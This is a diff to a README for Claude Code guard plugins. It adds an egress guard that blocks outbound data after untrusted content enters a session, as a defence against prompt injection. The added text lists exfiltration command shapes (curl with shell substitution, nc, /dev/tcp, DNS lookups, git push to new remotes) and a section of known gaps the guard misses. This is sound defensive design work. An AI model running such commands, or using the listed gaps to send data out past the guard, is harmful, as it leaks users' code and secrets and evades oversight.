@@ -38,6 +38,7 @@ Terraform as it is edited.
 | [secret-read-guard](mods/secret-read-guard) | Guard | CLI and Desktop | Blocks tool calls that read, print, or transmit credential material. |
 | [tf-lint](mods/tf-lint) | Guard and linter | CLI and Desktop | Blocks writes containing secrets and flags risky Terraform and workflow settings. |
 | [secret-allow-guard](mods/secret-allow-guard) | Reminder | CLI and Desktop | Warns when project or user settings contain literal credentials. |
+| [egress-guard](mods/egress-guard) | Guard | CLI and Desktop | After untrusted content enters a session, blocks sending data anywhere but the session's own git remotes. |
 
 <details>
 <summary>Detailed coverage and exceptions by mod</summary>
@@ -53,6 +54,8 @@ Terraform as it is edited.
 **tf-lint** — Denies edits, file-writing shell commands (`>`, `tee`, heredoc, `Set-Content`, `New-Item`, `sed -i`, `dd of=`, `git config`, `WriteAllText`, `open().write`) and MCP tool calls (mail, artifacts) that carry an AWS access key, a private key or an API token (GitHub, GitLab, npm, Slack, Anthropic, OpenAI, Stripe live, Google, Azure storage, Supabase), including a secret value filled in beside a name already in the file, a key in a `git commit` or `gh` message, and a key `sed` writes into `~/.aws/credentials`. Terraform that a shell command writes (`sed -i`, a heredoc, `tee`) is linted like a Write. Flags Terraform that hardcodes the `arn:aws:` partition, opens SSH/RDP to `0.0.0.0/0`, creates a KMS key without rotation or a 7-30 day deletion window, sets a GovCloud provider without FIPS endpoints, creates a static `aws_iam_access_key` or an `aws_iam_user_login_profile`, creates a long-lived Google service account key or Azure application or service principal secret, trusts GitHub OIDC without a pinned repo `sub` and an `aud` condition, grants a `*` principal without a condition, grants every action (`Action "*"`) or all of `iam:*` or `sts:*`, uses the AWS-managed `alias/aws/s3` or `alias/aws/ebs` key, turns an S3 public access block setting off or sets a public canned ACL, uses a GovCloud S3 backend or `terraform_remote_state` without `use_fips_endpoint`, or leaves a secret-named variable or output unmarked `sensitive` (or gives such a variable a literal default). Flags GitHub Actions workflows that pass static AWS keys instead of `role-to-assume`, or a stored Azure or Google credential instead of workload identity federation.
 
 **secret-allow-guard** — At session start, warns when a permission rule, an `env` value or an MCP server's `env` or `headers` value holds a literal secret, in the project's or your own `.claude/settings*.json`, `~/.claude.json` (yours and every project's MCP servers) or the project's `.mcp.json` ("Yes, and don't ask again" saves the whole command: `PGPASSWORD=`, `sshpass -p`, `mysql -p`, a bearer token, a `user:pass@` URL, an AWS, GitHub, OpenAI, npm, Slack or Supabase key, a private key), in a hook, status line or helper command (`apiKeyHelper`, `awsAuthRefresh`), in a JSON body or flag that holds a password (`"password": "..."`, `--admin-password`, `sqlcmd -P`, `gh secret set --body`), and when the project's `settings.local.json` is tracked by git or not git-ignored. It names the file and the count, never the value.
+
+**egress-guard** — Records when untrusted content enters the session, then denies sending data out to anywhere but the session's own destinations until the user types `/egress-release`. Untrusted content is a WebFetch or WebSearch result, any MCP tool's result (the desktop app's own `mcp__ccd_*` tools excepted), a download by `curl`, `wget`, `Invoke-WebRequest`/`Invoke-RestMethod`, httpie or `aria2c`, a `git clone`, a `gh` read (`gh issue view`, `gh pr view`, `gh api`, `gh search`), and a `Read`, `Grep` or `Glob` of a file outside the project, `~/.claude` and the temp folder. After that it denies: an HTTP call that sends data (`curl -d/-F/-T/--json/-X POST`, `wget --post-*`, `Invoke-WebRequest -Body/-InFile/-Method Post`, httpie items) or has a word the shell fills in (`curl "https://x/?q=$(cat f)"`); `nc`, `ncat`, `socat`, `telnet`, `openssl s_client`, `/dev/tcp`, `Send-MailMessage` and mail clients; `ssh`, `scp`, `sftp` and a remote `rsync`; `nslookup`, `dig`, `ping` and `Resolve-DnsName` of a name the shell builds; `npm`/`pnpm`/`yarn`/`cargo`/`uv`/`poetry publish`, `twine upload`, `docker`/`gem`/`nuget push`; `gh gist create`, `gh repo create`/`fork`, `gh api` writes and `gh pr`/`issue`/`release` writes to another repository; `git push` to a URL that was not a push URL at session start (read when the push runs, so a remote repointed by `git config` or an edit of `.git/config` is caught), `git push` with `-c`, `--git-dir` or `--receive-pack`, `git remote add`/`set-url` and `git send-email`; inline interpreter code that opens a connection (`python -c` with `requests.post`, `node -e` with `fetch`, .NET's `WebClient` in PowerShell); and every MCP tool whose name is not a read (`get_*`, `list_*`, `search_*`, `*_get`), such as `send_message`, `create_draft`, `publish_version` or a browser's `navigate`. A command that both downloads and sends (`curl x | curl -d @- y`) is denied in a clean session too. Destinations allowed after taint: the git remotes the session started with (so `git push`, `gh pr create` and `gh api` on the session's repository work as before) and `EGRESS_GUARD_ALLOW`.
 
 </details>
 
@@ -279,6 +282,7 @@ Some mods read a setting from the same `env` block. Each is optional.
 | Variable | Mod | Value |
 |---|---|---|
 | `SECRET_READ_ALLOW` | secret-read-guard | Comma-separated globs of files the guard leaves readable, such as `*.pem,test/fixtures/*.key,.npmrc`. A glob with no folder matches the file name anywhere; one with folders matches the end of the path; `~` is your home folder. Use it for public certificates and fixtures, not to open `.env` everywhere: a glob that matches `.env` anywhere or more than one kind of credential file (`*`, `**`, `*.*`, `.env*`, `**/.env`, `~/**`, `C:/**`), or that has a wildcard in a folder name (`app*/.env`, `test/**/x.key`), is ignored. Set it in managed settings: a repo's own `.claude/settings.json` can set an `env` value too, and managed settings override it. |
+| `EGRESS_GUARD_ALLOW` | egress-guard | Comma-separated destinations a session may still send to after it took in untrusted content, beside its own git remotes: a host (`hooks.example.com`), a host/path prefix (`github.com/acme`), a URL, or an MCP tool name or prefix (`mcp__claude-in-chrome__`). A bare `github.com`, `gitlab.com` or `bitbucket.org` is ignored. Set it in user or managed settings, not a repo's. |
 
 ## Development
 
@@ -292,7 +296,7 @@ mod, open it once in a Claude Code session so the engine writes its
 `.claude-plugin/types` folder (ignored by git), then run
 `npx -p typescript tsc -p mods/<name>`.
 
-terraform-guard, aws-guard, supply-chain-guard and secret-read-guard each carry the same
+terraform-guard, aws-guard, supply-chain-guard, secret-read-guard and egress-guard each carry the same
 `hooks/shell.ts`, which finds where a command line really runs a program
 (through `bash -c`, `env`, `xargs`, subshells, substitutions and PowerShell
 script blocks). Mods load folder by folder, so each keeps its own copy; CI
@@ -531,6 +535,49 @@ when it would be worth lifting.
   value or a whole `PWD` entry that starts like a path, `token_type=bearer`,
   and a `Bearer <placeholder>`; a secret of exactly one of those shapes is not
   flagged unless it has a known key format.
+- **egress-guard** keeps a prompt injection from sending data out on its own;
+  it is not a network control. Use the `sandbox` network allowlist in
+  managed settings for that.
+  - *Default:* after taint, every send is denied except to the session's own
+    git remotes and `EGRESS_GUARD_ALLOW`. Two other defaults were rejected.
+    Denying every sink after taint would block the `git push` that ends
+    most sessions after a docs lookup, and the guard would be turned off.
+    Denying only when a credential read also happened (the "lethal
+    trifecta") misses source code, which is what an injection most often
+    sends.
+  - *State:* the record is a `$.state` value the host holds in memory for
+    the session. Only this mod can write it, nothing of it is on disk, and
+    subagents and workflow agents share it with the main loop. Each Claude
+    Code process has its own, so concurrent sessions are independent. A
+    `startup` or `/clear` starts clean; a resume, fork or compaction keeps
+    what the process holds. A session with no record (a resume in a new
+    process, or a start the mod missed) counts as tainted, and so does a
+    state read that fails. `/egress-release` clears it only when the person
+    types it at the prompt or sends it over Remote Control; the same command
+    run by the model, a plugin or a scheduled task is refused. Another mod
+    can still rewrite the value through a `state.set` hook: mods are trusted
+    code.
+  - *Allowlist:* the remotes are read once at session start in the session's
+    folder. A push from another repository (`cd ../other && git push`) is
+    denied after taint unless its remote is in `EGRESS_GUARD_ALLOW`. That
+    setting takes hosts (`hooks.example.com`), host/path prefixes
+    (`github.com/acme`), URLs, and MCP tool names or prefixes
+    (`mcp__claude-in-chrome__`). A bare `github.com`, `gitlab.com` or
+    `bitbucket.org` is ignored because it would open every repository
+    there. Set it in user or managed settings: a cloned repo's
+    `.claude/settings.json` can set `env` too.
+  - *Missed:* a GET that carries data in its URL by a tool other than
+    the shell's HTTP clients (WebFetch, an MCP `fetch`, a browser's
+    `read_page`); a secret typed literally into a GET's URL; a script file
+    run by an interpreter (`python send.py`), which is not read; an MCP
+    tool that writes under a read name. Untrusted text that reaches the
+    session without one of the listed sources is also missed: a file inside
+    the project (a cloned repo's README after `git clone` taints, but an
+    old checkout does not), a package's install script, and a `cat` of a
+    file outside the project.
+  - *Over-denied:* `curl -o out.json` beside an allowlisted host can read as
+    a second host; `ssh` to a host given without `user@` is denied after
+    taint even when the host is allowed.
 
 ### Limits noted in the Dec 11 audit
 
